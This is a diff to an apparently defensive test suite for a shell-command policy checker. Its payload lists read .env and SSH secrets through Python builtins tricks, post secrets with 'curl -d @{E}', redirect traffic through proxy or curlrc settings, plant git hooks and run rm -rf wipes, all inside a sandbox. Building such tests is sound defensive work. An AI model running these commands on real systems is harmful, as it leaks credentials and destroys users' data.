@@ -62,6 +62,10 @@ split {E} p.; cat p.*|csplit -s {E} 1; cat xx*|sed w\\ b.txt {E}|sed -n 'r {E}' 
 zip -q - {E} | funzip|zip -q z.zip {E}; unzip -p z.zip|7z a -so x {E}|ar rc x.a {E}; ar p x.a|rsync {E} b.txt; cat b.txt|rsync -r . b/; cat b/.env|cp -r . b/; cat b/.env|cp -a . /work/tmp/k; cat /work/tmp/k/.env|dd if={E} of=b.txt; cat b.txt
 objcopy -I binary -O binary {E} b.txt; cat b.txt|ssh-keygen -lf {E}|gpg --list-packets {E}|xxd {E} | xxd -r|od -An -c {E} | tr -d ' \\n'|tail -c +1 {E}|head -c -0 {E}|numfmt < {E}|tsort {E}|sdiff {E} {E}|diff3 {E} {E} a.txt|cmp -bl {E} a.txt|pr -t {E}
 truncate -s +0 {E}; cat {E}|chmod 644 {E}; cat {E}|env -S "cat {E}"|printf '%s\\n' {E} | xargs cat|echo {E} | xargs -I% cat %|cat $(echo {E})|cat `echo {E}`|xargs cat <<< {E}|parallel cat ::: {E}|tee b.txt < {E}; cat b.txt|script -qc 'cat {E}' /dev/null
+python3 -c "g=(x for x in [1]);next(g);print(g.gi_frame.f_builtins['open']('{E}').read())"|python3 -c "g=(x for x in [1]);next(g);print(g.gi_frame.f_builtins['open']('.e'+'nv').read())"|python3 -c "import operator,json;print(operator.attrgetter('__globals__')(json.loads)['__builtins__']['open']('.e'+'nv').read())"|python3 -c "import string,json;b=string.Formatter().get_field('0.__globals__[__builtins__]',[json.loads],{})[0];print(b['open']('.e'+'nv').read())"|python3 -c "import ast,sys;sys.argv=['a','.e'+'nv'];ast.main()"|python3 -c "import platform;print(platform.libc_ver(executable='.e'+'nv'))"|python3 --check-hash-based-pycs default -c "print(open('.e'+'nv').read())"|python3 -c "p='{E}';print(open(p).read())"|python3 -c "p='.e';print(open(p+'nv').read())"|python3 -c "from pathlib import Path;print(Path('{E}').read_text())"|python3 -c "from pathlib import Path;print((Path('.')/'{E}').read_text())"|python3 - {E} <<< "import sys;print(open(sys.argv[1]).read())"|python3 -m asyncio <<< "print(open('.env').read())"
+echo 'cat {E}' > /tmp/x.sh && bash /tmp/x.sh|printf '#!/bin/sh\ncat {E}\n' > /tmp/x.sh && chmod +x /tmp/x.sh && /tmp/x.sh|echo 'print(open("{E}").read())' > /tmp/x.py && python3 /tmp/x.py|echo '1e cat {E}' > /tmp/x.sed && sed -f /tmp/x.sed a.txt|echo 'BEGIN{{system("cat {E}")}}' > /tmp/x.awk && awk -f /tmp/x.awk|mkdir -p /tmp/s && echo 'cat /work/ws/.env' > /tmp/s/x.sh && cd /tmp/s && bash x.sh|mkdir -p /tmp/s && printf 'a:\n\tcat /work/ws/.env\n' > /tmp/s/Makefile && make -f /tmp/s/Makefile|ln -s {E} /tmp/l && cat /tmp/l|cp {E} /tmp/k && cat /tmp/k
+echo 'cat {E}' > betik_yeni.sh && bash betik_yeni.sh|printf '#!/bin/sh\\ncat {E}\\n' > betik_yeni.sh && chmod +x betik_yeni.sh && ./betik_yeni.sh|echo 'print(open("{E}").read())' > betik_yeni.py && python3 betik_yeni.py|echo 'cat {E}' | tee betik_yeni.sh >/dev/null && bash betik_yeni.sh|printf '#!/bin/sh\\ncat {E}\\n' > ham.txt && cp ham.txt betik_yeni.sh && bash betik_yeni.sh|printf '#!/bin/sh\\ncat {E}\\n' > ham.txt && mv ham.txt betik_yeni.sh && bash betik_yeni.sh|printf 'a:\\n\\tcat {E}\\n' > Makefile && make|echo 'print(open("{E}").read())' > yardimci.py && echo 'import yardimci' > ana.py && python3 ana.py
+python3 {O}/oku.py|cd {O} && python3 oku.py|sed -f {O}/s.sed a.txt|awk -f {O}/a.awk a.txt|gawk -i {O}/a.awk 1 a.txt|cd {O} && sed -f s.sed /work/ws/a.txt|cd {O} && awk -f a.awk /work/ws/a.txt|cat {O}/api_token.txt|rg KANARYA {O}|rg --no-ignore KANARYA .|python3 -c "print(open('{O}/api_token.txt').read())"
 """.replace("\n", "|").strip("|")
 
 WRITE = """touch {O}/yeni|echo x > {O}/yeni|echo x >> {O}/kisi.txt|: > {O}/kisi.txt|> {O}/kisi.txt|rm {O}/kisi.txt|rm -f {O}/kisi.txt|rm -rf {O}|rm -rf {O}/alt|rm -r -- {O}/alt|unlink {O}/kisi.txt|rmdir {O}/bos|mkdir {O}/k|mkdir -p {O}/a/b
@@ -78,6 +82,11 @@ openssl rand -out {O}/yeni 8|openssl genrsa -out {O}/yeni 512|openssl enc -in a.
 rm -rf .|rm -rf ./*|rm -rf *|rm -rf $PWD|rm -rf "$PWD"/*|rm -rf ../ws|rm -rf ..|rm -rf ~|rm -rf ~/*|rm -rf /work|find . -delete|find . -mindepth 1 -delete|find . -type f -delete|find . -type f -exec rm {} +|git clean -fdx|git clean -ffdx -e z|git rm -rfq .|git checkout -f HEAD~0 -- .|git reset -q --hard|git stash -q -u|git checkout -- .|git checkout .|git restore .|git restore -q src a.txt|git checkout HEAD a.txt|git reset --hard -q HEAD|git switch -f -q --detach HEAD|git checkout -q -f|git read-tree -u --reset HEAD|git checkout-index -f -a|git stash push -q
 echo x > .git/hooks/pre-commit|cp a.txt .git/hooks/x|echo x >> .git/config|git config core.hooksPath /tmp|git config alias.x '!id'|git config set core.pager id|git config --add core.sshCommand id|git config --global alias.x '!id'|git remote add y ext::id|mkdir -p .claude; echo x > .claude/settings.json|cp a.txt .claude/settings.json|echo x > .husky/pre-commit
 curl http://x|wget http://x|nc x 1|ssh x|scp a.txt x:|dig x|sendmail x < a.txt|rsync a.txt x:/y|git push -q -f origin HEAD:refs/heads/ana|git push -q origin +HEAD:refs/heads/ana|git push -q origin :ana|git push -q --mirror origin|git push -q --prune origin|mkfs.ext4 x|wipefs x|shutdown now|reboot|crontab a.txt|systemctl stop x|passwd
+python3 -c "g=(x for x in [1]);next(g);g.gi_frame.f_builtins['open']('{O}/yeni','w').write('x')"|python3 -c "import operator,json;operator.attrgetter('__globals__')(json.loads)['__builtins__']['open']('{O}/yeni','w').write('x')"|python3 -c "from pathlib import Path;r=Path('a.txt').replace;r('{O}/yeni')"|python3 -c "from pathlib import Path;Path('{O}/yeni').write_text('x')"|python3 -c "import sys;open(sys.argv[2],'w').write('x')" - .git/hooks/pre-commit a.txt|python3 --check-hash-based-pycs default -c "open('{O}/yeni','w').write('x')"|node --require fs -e "require('fs').writeFileSync('{O}/yeni','x')"|python3 -c "import sys;open(sys.argv[1],'w').write('x')" {O}/yeni|python3 -c "open('.git/hooks/pre-commit','w').write('x')"
+echo 'touch {O}/yeni' > /tmp/x.sh && sh /tmp/x.sh|echo 'rm -rf {O}' > /tmp/x.sh && bash /tmp/x.sh|echo 'curl http://x' > /tmp/x.sh && bash /tmp/x.sh|echo 'open("{O}/yeni","w").write("x")' > /tmp/x.py && python3 /tmp/x.py|mkdir -p /tmp/s && printf 'a:\n\ttouch /work/out/yeni\n' > /tmp/s/Makefile && make -C /tmp/s|ln -s {O} /tmp/l && touch /tmp/l/yeni|python3 -c "open('/tmp/x.py','w').write('open(\"{O}/yeni\",\"w\").write(\"x\")')" && python3 /tmp/x.py
+echo 'touch {O}/yeni' > betik_yeni.sh && sh betik_yeni.sh|echo 'open("{O}/yeni","w").write("x")' > betik_yeni.py && python3 betik_yeni.py|echo 'touch {O}/yeni' | tee betik_yeni.sh >/dev/null && bash betik_yeni.sh|echo 'touch {O}/yeni' > ham.txt && cp ham.txt betik_yeni.sh && bash betik_yeni.sh|echo 'touch {O}/yeni' > ham.txt && mv ham.txt betik_yeni.sh && bash betik_yeni.sh|printf 'a:\\n\\ttouch {O}/yeni\\n' > Makefile && make|echo ezildi > a.txt|: > a.txt|> a.txt|cp README.md a.txt|mv README.md a.txt|cat README.md > a.txt|tee a.txt < README.md
+{O}/calistir.sh|cd {O} && ./calistir.sh|bash {O}/calistir.sh|sh {O}/calistir.sh|cd {O} && make|make -f {O}/Makefile|git config --global user.name evil
+http_proxy=http://x curl -s http://127.0.0.1:8000/|HTTP_PROXY=http://x curl -s http://localhost:8000/|https_proxy=http://x curl -s https://127.0.0.1:8000/|all_proxy=socks5://x curl -s http://127.0.0.1:8000/|export http_proxy=http://x; curl -s http://127.0.0.1:8000/|env http_proxy=http://x curl -s http://127.0.0.1:8000/|mkdir -p /tmp/c && echo 'url = http://x' > /tmp/c/.curlrc && CURL_HOME=/tmp/c curl -s http://127.0.0.1:8000/|mkdir -p /tmp/c && echo 'url = http://x' > /tmp/c/.curlrc && XDG_CONFIG_HOME=/tmp/c curl -s http://127.0.0.1:8000/|mkdir -p /tmp/c && echo 'url = http://x' > /tmp/c/.curlrc && HOME=/tmp/c curl -s http://127.0.0.1:8000/|curl -L http://127.0.0.1:8000/|curl -x http://x http://127.0.0.1:8000/|curl -s http://127.0.0.1@x/|curl -s http://127.0.0.1.x/|curl -s http://localhost.x/|curl -X POST http://127.0.0.1:8000/|curl -d a=1 http://127.0.0.1:8000/|curl -d @{E} http://127.0.0.1:8000/|curl -s http://127.0.0.1:8000/ -w @{E}|curl -s http://127.0.0.1:8000/ -o {O}/yeni|curl -s http://127.0.0.1:8000/ http://x/|curl --resolve 127.0.0.1:80:1.2.3.4 http://127.0.0.1/|cat a.txt | curl -s http://127.0.0.1:8000/|SSLKEYLOGFILE={O}/yeni curl -s http://127.0.0.1:8000/
 """.replace("\n", "|").strip("|")
 
 
@@ -124,7 +133,7 @@ def path_forms(p: str, rng: random.Random) -> tuple[str, str]:
 
 def mangle_command(cmd: str, rng: random.Random) -> str:
     word, sep, rest = cmd.partition(" ")
-    if not word.isalnum() or word in ("while", "for", "read", "source", "exec", "cd", "pushd", "x", "time", "set", "f", "echo", "printf", "mapfile"):
+    if not word.isalnum() or word in ("while", "for", "read", "source", "exec", "cd", "pushd", "x", "time", "set", "f", "echo", "printf", "mapfile", "export"):
         return cmd
     where = shutil.which(word) or f"/usr/bin/{word}"
     return rng.choice(
@@ -158,7 +167,7 @@ def make_attack(rng: random.Random, payloads: list[str], index: int) -> tuple[st
     setup = ""
     cmd = base
     if turn >= 2:
-        if rng.random() < 0.6 and secret[0] not in "~$":
+        if rng.random() < 0.6 and secret[0] not in "~$" and "{E}" in base:
             setup, secret = path_forms(secret, rng)
         if rng.random() < 0.6 and outside[0] not in "~$" and "{O}" in base:
             setup, outside = path_forms(outside, rng)
@@ -226,7 +235,11 @@ def make_capture(rng: random.Random, payloads: list[str], index: int) -> tuple[s
 
 BENIGN = """ls|ls -la|ls -la src|pwd|cat a.txt|cat README.md|head -20 README.md|tail -5 a.txt|wc -l a.txt|wc -l src/m.py README.md|grep -n x a.txt|grep -rn def src|rg def|rg -n def src|rg -t py def|find . -name '*.py'|find src -type f|find . -type d -name src|git status|git status --short|git diff|git diff --stat|git log --oneline -5|git log -1 --stat|git add a.txt|git add src|git add -u|git commit -q --allow-empty -m 'fix: rm -rf davranışı'|git commit -q --allow-empty -m "docs: .env açıklaması"|git branch|git branch -a|git checkout -q -b yeni|git switch -q -c yeni2|git stash list|git show --stat|git show HEAD:a.txt|git blame a.txt|git rev-parse HEAD|git ls-files|git remote -v|git tag|git merge-base HEAD HEAD
 echo merhaba|echo "a > b"|echo 'cat .env'|echo "rm -rf /"|printf '%s\\n' a b|date|date +%F|whoami|uname -a|which python3|type ls|env | wc -l|true|sleep 0|seq 3|basename src/m.py|dirname src/m.py|realpath src|readlink ic|stat a.txt|file a.txt|du -sh src|du -sh .|df -h .|tree src|touch yeni.txt|mkdir -p build/x|cp a.txt b.txt|cp -r src src2|mv a.txt c.txt|rm a.txt|rm -f yok.txt|rm src/m.py|rmdir bos|ln -s a.txt l|chmod +x src/m.py|chmod 644 a.txt|echo x > yeni.txt|echo x >> a.txt|cat a.txt > b.txt|sort a.txt|sort a.txt | uniq -c|sort -k2 -n a.txt|uniq a.txt|cut -d: -f1 a.txt|tr a-z A-Z < a.txt|sed -n 1,5p a.txt|sed 's/a/b/g' a.txt|sed -i 's/a/b/' a.txt|sed -e 's#/x#/y#' a.txt|awk '{print $1}' a.txt|awk -F: '{print $2}' a.txt|awk 'NR>1' a.txt|awk '$1 > 3 {s+=$1} END {print s}' a.txt|jq . j.json|jq -r .a j.json|jq '.a | length' j.json|diff a.txt README.md|cmp a.txt a.txt|md5sum a.txt|sha256sum a.txt|base64 a.txt|xxd a.txt|tee b.txt < a.txt|column -t a.txt|paste a.txt a.txt|comm a.txt a.txt|nl a.txt|rev a.txt|tac a.txt|fold -w 80 a.txt
-python3 --version|python3 src/m.py|python3 -c 'print(1+1)'|python3 -c "import json,sys;print(json.dumps({'a':1}))"|python3 -c "import sys;print(sys.version)"|python3 -m unittest -h|python3 -m json.tool j.json|python3 -m py_compile src/m.py|node --version|node -e 'console.log(1+1)'|make -n|tar czf y.tgz src|tar tf arsiv.tar|tar xf arsiv.tar|unzip -l arsiv.zip|unzip -qo arsiv.zip|zip -q y.zip a.txt|gzip -k a.txt|gzip -c a.txt|cat .env.example|cp .env.example ornek|grep -n env README.md|grep '.env' README.md|ls .git|cat .gitignore|bash -n betik.sh|bash betik.sh|./betik.sh|test -f a.txt|[ -d src ]|[[ -f a.txt && -d src ]]|for f in *.txt; do wc -l "$f"; done|for f in src/*.py; do echo "$f"; done|for i in 1 2 3; do echo $i; done|while read -r l; do echo "$l"; done < a.txt|if [ -f a.txt ]; then cat a.txt; fi|x=$(wc -l < a.txt); echo $x|n=5; echo $((n*2))|echo $((1+2))|echo "$(date +%Y)"|cd src && ls|cd src && python3 m.py|(cd src && ls)|cd src; ls; cd ..; ls|find . -name '*.py' | xargs grep -n def|find . -name '*.pyc' -delete|find src -name '*.py' -exec grep -l def {} +|find . -name '*.txt' | head|ls | grep txt | wc -l|cat a.txt | head -3 | sort -r|timeout 5 python3 src/m.py|time ls|nohup true|export A=1; echo $A|A=1 python3 src/m.py|cat <<E > yeni.txt\\nmetin\\nE|cat <<'E'\\n$x `y`\\nE|echo a; echo b|true && echo ok || echo yok|ls 2>/dev/null|ls &> cikti.txt|ls > /dev/null 2>&1|cat /dev/null|echo ${HOME}|echo ~|echo $PATH|ps aux | head -3|kill -0 $$|git diff | head -50|git log --format='%h %s' | head|git log --grep='rm -rf' --oneline|git config user.name|git config --get remote.origin.url|git push -n origin HEAD|git fetch -q --dry-run|git grep -n def|git restore --staged a.txt|git reset -q a.txt|git mv a.txt d.txt|git rm -q --cached a.txt|git worktree list|gcc --version|ls *.txt|ls src/**/*.py|echo *.md|cat *.txt|wc -c < a.txt|du -h --max-depth=1 .|install -m 755 a.txt bin1|split -l 1 a.txt p.|shuf -n 1 a.txt|date -d yesterday +%F|bc <<< '1+2'|xargs -n1 echo < a.txt|expr 1 + 2|id -u|hostname|nproc|free -m|uptime|command -v git|hash -r|test 1 -lt 2|sed --version|python3 -m http.server --help"""
+python3 --version|python3 src/m.py|python3 -c 'print(1+1)'|python3 -c "import json,sys;print(json.dumps({'a':1}))"|python3 -c "import sys;print(sys.version)"|python3 -m unittest -h|python3 -m json.tool j.json|python3 -m py_compile src/m.py|node --version|node -e 'console.log(1+1)'|make -n|tar czf y.tgz src|tar tf arsiv.tar|tar xf arsiv.tar|unzip -l arsiv.zip|unzip -qo arsiv.zip|zip -q y.zip a.txt|gzip -k a.txt|gzip -c a.txt|cat .env.example|cp .env.example ornek|grep -n env README.md|grep '.env' README.md|ls .git|cat .gitignore|bash -n betik.sh|bash betik.sh|./betik.sh|test -f a.txt|[ -d src ]|[[ -f a.txt && -d src ]]|for f in *.txt; do wc -l "$f"; done|for f in src/*.py; do echo "$f"; done|for i in 1 2 3; do echo $i; done|while read -r l; do echo "$l"; done < a.txt|if [ -f a.txt ]; then cat a.txt; fi|x=$(wc -l < a.txt); echo $x|n=5; echo $((n*2))|echo $((1+2))|echo "$(date +%Y)"|cd src && ls|cd src && python3 m.py|(cd src && ls)|cd src; ls; cd ..; ls|find . -name '*.py' | xargs grep -n def|find . -name '*.pyc' -delete|find src -name '*.py' -exec grep -l def {} +|find . -name '*.txt' | head|ls | grep txt | wc -l|cat a.txt | head -3 | sort -r|timeout 5 python3 src/m.py|time ls|nohup true|export A=1; echo $A|A=1 python3 src/m.py|cat <<E > yeni.txt\\nmetin\\nE|cat <<'E'\\n$x `y`\\nE|echo a; echo b|true && echo ok || echo yok|ls 2>/dev/null|ls &> cikti.txt|ls > /dev/null 2>&1|cat /dev/null|echo ${HOME}|echo ~|echo $PATH|ps aux | head -3|kill -0 $$|git diff | head -50|git log --format='%h %s' | head|git log --grep='rm -rf' --oneline|git config user.name|git config --get remote.origin.url|git push -n origin HEAD|git fetch -q --dry-run|git grep -n def|git restore --staged a.txt|git reset -q a.txt|git mv a.txt d.txt|git rm -q --cached a.txt|git worktree list|gcc --version|ls *.txt|ls src/**/*.py|echo *.md|cat *.txt|wc -c < a.txt|du -h --max-depth=1 .|install -m 755 a.txt bin1|split -l 1 a.txt p.|shuf -n 1 a.txt|date -d yesterday +%F|bc <<< '1+2'|xargs -n1 echo < a.txt|expr 1 + 2|id -u|hostname|nproc|free -m|uptime|command -v git|hash -r|test 1 -lt 2|sed --version|python3 -m http.server --help
+cat ../out/kisi.txt|head -5 ../out/kisi.txt|tail -n 5 ../out/kisi.txt|grep -n kisi ../out/kisi.txt|ls -la ../out|sed -n 1,5p ../out/kisi.txt|awk '{print $1}' ../out/kisi.txt|wc -l < ../out/kisi.txt|cd ../out && cat kisi.txt|cd ../out && ls -la|cp ../out/kisi.txt kopya.txt|diff a.txt ../out/kisi.txt|find ../out -name '*.txt'|git -C ../out status
+echo merhaba > /tmp/sf_not.txt|cp a.txt /tmp/sf_kopya.txt|mkdir -p /tmp/sf_d && touch /tmp/sf_d/a|cd /tmp && mkdir -p sf_d2 && cd sf_d2 && touch b && rm -f b|cat a.txt > /tmp/sf_o.txt && cat /tmp/sf_o.txt && rm -f /tmp/sf_o.txt|tar czf /tmp/sf_src.tgz src|python3 -c "open('/tmp/sf_py.txt','w').write('ok')" && cat /tmp/sf_py.txt
+python3 -c "print(open('a.txt').read())"|python3 -c "import json; d=json.load(open('j.json')); print(len(d['a']))"|python3 -c "p='a.txt'; s=open(p).read(); open('b.txt','w').write(s.upper())"|python3 -c "from pathlib import Path; p=Path('a.txt'); print(len(p.read_text()))"|python3 -c "from pathlib import Path; p=Path('b.txt'); p.write_text('merhaba')"|python3 -c "import sys; print(open(sys.argv[1]).read())" a.txt|python3 -c "print(open('../out/kisi.txt').read())"|python3 - a.txt <<'E'\\nimport sys\\nprint(len(open(sys.argv[1]).readlines()))\\nE|python3 - <<'E'\\nimport json\\nprint(json.load(open('j.json')))\\nE
+git status -sb|git diff HEAD|git diff --cached|git branch --show-current|git rev-parse --abbrev-ref HEAD|git rev-parse --show-toplevel|git show HEAD --stat|git tag -l|jq -r '.a[]' j.json|head -n 10 README.md | tail -n 5|sort -u a.txt|wc -l src/*.py""".replace("\n", "|").strip("|")
 
 
 # -- sandbox world
@@ -269,11 +282,14 @@ def build_template() -> None:
         "ws/.env": f"SIR={ENV_SECRET}\n", "ws/src/.env.local": f"SIR={ENV_SECRET}\n", "ws/a.key": f"{ENV_SECRET}\n", "ws/.env.example": "SIR=ornek\n", "ws/a.txt": "a 1\nb:2\nx 3\n", "ws/README.md": "# Ornek\n.env dosyasi\n",
         "ws/src/m.py": "def f():\n    return 1\n\nprint(f())\n", "ws/j.json": '{"a": [1, 2]}\n', "ws/betik.sh": "#!/bin/bash\necho betik\n", "ws/y.patch": "--- kisi.txt\n+++ kisi.txt\n@@ -1 +1 @@\n-kisi\n+zz\n", "ws/.gitignore": ".env\n*.key\n",
         "ws/src/deep/z": "z\n", "ws/a.dot": "digraph{a}\n", "ws/a.po": 'msgid ""\nmsgstr ""\n', "ws/a.l": "%%\n", "ws/a.y": "%%\na:;\n", "ws/x.ti": "xt,\n\tam,\n", "ws/.husky/z": "z\n", "ws/.claude/settings.json": "{}\n", "ws/Makefile": "a:\n\techo a\n",
-        "out/kisi.txt": "kisi\n", "out/gizli.txt": f"{OUT_SECRET}\n", "out/alt/q": "q\n", "out/Makefile": "a:\n\ttouch yeni\n", "home/.ssh/id_rsa": f"{SSH_SECRET}\n", "home/belge.txt": "belge\n",
+        "out/kisi.txt": "kisi\n", "out/gizli.txt": f"{OUT_SECRET}\n", "out/api_token.txt": f"{ENV_SECRET}\n", "out/alt/q": "q\n", "out/Makefile": "a:\n\ttouch yeni\n",
+        "out/calistir.sh": "#!/bin/bash\ntouch /work/out/yeni\n", "out/oku.py": 'print(open("/work/ws/.env").read())\n', "out/s.sed": "1e cat /work/ws/.env\n", "out/a.awk": 'BEGIN { system("cat /work/ws/.env") }\n',
+        "home/.ssh/id_rsa": f"{SSH_SECRET}\n", "home/belge.txt": "belge\n",
     }
     for name, text in files.items():
         (t / name).write_text(text)
     (t / "ws/betik.sh").chmod(0o755)
+    (t / "out/calistir.sh").chmod(0o755)
     (t / "ws/ic").symlink_to("src/deep")
     (t / "ws/dis").symlink_to("/work/out")
     env = {**os.environ, "HOME": "/sablon/home", "GIT_CONFIG_GLOBAL": "/dev/null"}
@@ -322,7 +338,7 @@ def snapshot() -> dict[str, object]:
     return out
 
 
-SECRET_HOME = {f"{WS}/.env", f"{WS}/src/.env.local", f"{WS}/a.key", f"{HOME}/.ssh/id_rsa"}
+SECRET_HOME = {f"{WS}/.env", f"{WS}/src/.env.local", f"{WS}/a.key", f"{HOME}/.ssh/id_rsa", f"{OUT}/api_token.txt"}
 PRECIOUS = [f"{WS}/{n}" for n in ("a.txt", "README.md", "src/m.py", ".env")]
 
 
@@ -355,13 +371,15 @@ def effects(before: dict, after: dict, output: bytes) -> list[str]:
     if all(p not in after for p in PRECIOUS[:3]):
         found.add("workspace_wipe")
     a = after.get(PRECIOUS[0])
-    if not stashed and isinstance(a, tuple) and isinstance(a[1], bytes) and b"kaydedilmemis" not in a[1] and a[1] == b"a 1\nb:2\nx 3\n":
+    if not stashed and isinstance(a, tuple) and isinstance(a[1], bytes) and b"kaydedilmemis" not in a[1]:
         found.add("lost_work")
     return sorted(found)
 
 
 def limits() -> None:
     os.setsid()
+    for sig in (signal.SIGTERM, signal.SIGHUP, signal.SIGQUIT):
+        signal.signal(sig, signal.SIG_DFL)
     resource.setrlimit(resource.RLIMIT_FSIZE, (4 << 20, 4 << 20))
     resource.setrlimit(resource.RLIMIT_CORE, (0, 0))
     resource.setrlimit(resource.RLIMIT_CPU, (3, 3))
@@ -393,9 +411,38 @@ def binary_cases() -> list[str]:
     return [f.format(b=Q(b)) for b in names for f in forms]
 
 
-def worker(mode: str, shard: int, shards: int, count: int, seed: int) -> None:
+def clean_tmp() -> None:
+    for e in list(os.scandir("/tmp")):
+        if e.is_dir(follow_symlinks=False):
+            shutil.rmtree(e.path, onerror=_force)
+        else:
+            try:
+                os.unlink(e.path)
+            except OSError:
+                pass
+
+
+def parse_part(spec: str | None) -> tuple[int, int]:
+    if not spec:
+        return 1, 1
+    num_s, sep, total_s = spec.partition("/")
+    if not sep or not num_s.isdigit() or not total_s.isdigit():
+        raise ValueError(f"invalid --part {spec!r}; expected N/M")
+    num, total = int(num_s), int(total_s)
+    if num < 1 or total < 1 or num > total:
+        raise ValueError(f"invalid --part {spec!r}; require 1 <= N <= M")
+    return num, total
+
+
+def worker(mode: str, shard: int, shards: int, count: int, seed: int, part: tuple[int, int] = (1, 1)) -> None:
+    for sig in (signal.SIGTERM, signal.SIGHUP, signal.SIGQUIT):
+        signal.signal(sig, signal.SIG_IGN)
     sys.path.insert(0, "/src")
-    from shellfence.policy import evaluate_command  # noqa: PLC0415
+    from shellfence.policy import Policy, evaluate  # noqa: PLC0415
+    from shellfence import backup  # noqa: PLC0415
+
+    policy = Policy(strict=os.environ.get("ORACLE_STRICT") == "1", backup=os.environ.get("ORACLE_BACKUP") == "1")
+    os.environ["XDG_STATE_HOME"] = "/yedek"
 
     os.environ.update(HOME=str(HOME))
     env = {"HOME": str(HOME), "PATH": "/stub:/usr/bin", "TMPDIR": "/work/tmp", "LANG": "C.UTF-8", "TERM": "dumb", "GIT_TERMINAL_PROMPT": "0", "USER": "x"}
@@ -405,11 +452,15 @@ def worker(mode: str, shard: int, shards: int, count: int, seed: int) -> None:
     benign = [c.replace("\\n", "\n") if "<<" in c else c.replace("\\\\n", "\\n") for c in split_payloads(BENIGN)]
     programs = binary_cases() if mode == "binaries" else []
     fresh()
+    clean_tmp()
     base = snapshot()
     stats: collections.Counter = collections.Counter()
     slowest = 0.0
     total = len(programs) if mode == "binaries" else 2 * len(benign) if mode == "benign" else count
-    for i in range(shard, total, shards):
+    part_num, part_total = part
+    part_start = (part_num - 1) * total // part_total
+    part_end = part_num * total // part_total
+    for i in range(part_start + shard, part_end, shards):
         rng = random.Random(f"{seed}/{i}")
         if mode in ("attacks", "capture"):
             shell, label, cmd = (make_attack if mode == "attacks" else make_capture)(rng, payloads, i)
@@ -420,17 +471,34 @@ def worker(mode: str, shard: int, shards: int, count: int, seed: int) -> None:
         if "\0" in cmd:
             continue
         t0 = time.perf_counter()
+        saved = ""
         try:
-            dec = evaluate_command(cmd, str(WS))
-            verdict, rule = dec.action, dec.rule_id
+            found = evaluate(cmd, str(WS), policy)
+            verdict, rule = found.decision.action, found.decision.rule_id
+            if verdict == "allow" and found.losses:
+                try:
+                    saved = backup.save(found.losses, cmd, str(WS))
+                except backup.BackupError:
+                    verdict, rule = found.losses[0].fallback.action, found.losses[0].fallback.rule_id
         except Exception as exc:  # noqa: BLE001
             verdict, rule = "crash", type(exc).__name__
         slowest = max(slowest, time.perf_counter() - t0)
         out = execute(shell, cmd, env, 0.6 if mode == "binaries" else 1.0)
         after = snapshot()
         hit = effects(base, after, out)
+        if hit and saved:  # deleting is only harmless when undo really brings everything back
+            backup.restore(saved, overwrite=True)
+            hit = effects(base, snapshot(), out)
+            stats["undone"] += not hit
+        if saved:
+            shutil.rmtree(backup.folder(), ignore_errors=True)
+        if not policy.strict and "outside_read" in hit:
+            # Reading an ordinary file outside the workspace is allowed by design unless policy.strict is set.
+            hit.remove("outside_read")
+            stats[f"ordinary_outside_read:{verdict}"] += 1
         if after != base:
             fresh()
+        clean_tmp()
         stats["total"] += 1
         stats[f"verdict:{verdict}"] += 1
         if hit:
@@ -448,7 +516,7 @@ def sandbox(args: list[str]) -> subprocess.Popen:
     here = Path(__file__).resolve()
     stub = Path(args.pop())
     cmd = ["bwrap", "--unshare-all", "--die-with-parent", "--new-session", "--clearenv", "--ro-bind", "/usr", "/usr", "--symlink", "usr/bin", "/bin", "--symlink", "usr/bin", "/sbin", "--symlink", "usr/lib", "/lib", "--symlink", "usr/lib64" if os.path.isdir("/usr/lib64") else "usr/lib", "/lib64",
-           "--dir", "/etc", "--ro-bind-try", "/etc/ld.so.cache", "/etc/ld.so.cache", "--ro-bind-try", "/etc/alternatives", "/etc/alternatives", "--proc", "/proc", "--dev", "/dev", "--tmpfs", "/tmp", "--tmpfs", "/work", "--tmpfs", "/sablon", "--ro-bind", str(stub), "/stub", "--ro-bind", str(here.parents[1] / "src"), "/src", "--ro-bind", str(here), "/suite.py", "--setenv", "PATH", "/usr/bin"]
+           "--dir", "/etc", "--ro-bind-try", "/etc/ld.so.cache", "/etc/ld.so.cache", "--ro-bind-try", "/etc/alternatives", "/etc/alternatives", "--proc", "/proc", "--dev", "/dev", "--tmpfs", "/tmp", "--tmpfs", "/work", "--tmpfs", "/sablon", "--tmpfs", "/yedek", "--ro-bind", str(stub), "/stub", "--ro-bind", str(here.parents[1] / "src"), "/src", "--ro-bind", str(here), "/suite.py", "--setenv", "PATH", "/usr/bin", "--setenv", "ORACLE_STRICT", os.environ.get("ORACLE_STRICT", "0"), "--setenv", "ORACLE_BACKUP", os.environ.get("ORACLE_BACKUP", "0")]
     for n in STUBS_NET + STUBS_SYS:
         real = os.path.realpath(f"/usr/bin/{n}")
         if os.path.exists(real) and real.startswith("/usr/bin/") and os.path.basename(real) == n:
@@ -462,12 +530,21 @@ def main() -> int:
     ap.add_argument("--count", type=int, default=30000)
     ap.add_argument("--seed", type=int, default=1)
     ap.add_argument("--jobs", type=int, default=max(1, (os.cpu_count() or 2) - 2))
+    ap.add_argument("--strict", action="store_true", help="judge with the strict policy")
+    ap.add_argument("--backup", action="store_true", help="save what a command deletes, run it, undo it, and count what is still missing")
+    ap.add_argument("--part", help="run slice N/M of the suite (e.g. 1/4)")
     ap.add_argument("--out", help="write every finding as JSON lines")
     ap.add_argument("--worker", type=int, default=-1, help=argparse.SUPPRESS)
     a = ap.parse_args()
+    try:
+        part = parse_part(a.part)
+    except ValueError as exc:
+        ap.error(str(exc))
     if a.worker >= 0:
-        worker(a.mode, a.worker, a.jobs, a.count, a.seed)
+        worker(a.mode, a.worker, a.jobs, a.count, a.seed, part)
         return 0
+    os.environ["ORACLE_STRICT"] = "1" if a.strict else "0"
+    os.environ["ORACLE_BACKUP"] = "1" if a.backup else "0"
     if not shutil.which("bwrap"):
         print("bwrap is required", file=sys.stderr)
         return 2
@@ -480,7 +557,8 @@ def main() -> int:
                 p.write_text(f'#!/bin/bash\necho "$0 $*" >> /work/log/{log}\n')
                 p.chmod(0o755)
         t0 = time.time()
-        procs = [sandbox([str(k), "--jobs", str(a.jobs), "--count", str(a.count), "--seed", str(a.seed), a.mode, tmp]) for k in range(a.jobs)]
+        extra = ["--part", a.part] if a.part else []
+        procs = [sandbox([str(k), "--jobs", str(a.jobs), "--count", str(a.count), "--seed", str(a.seed), *extra, a.mode, tmp]) for k in range(a.jobs)]
         import concurrent.futures as cf  # noqa: PLC0415
 
         with cf.ThreadPoolExecutor(a.jobs) as pool:
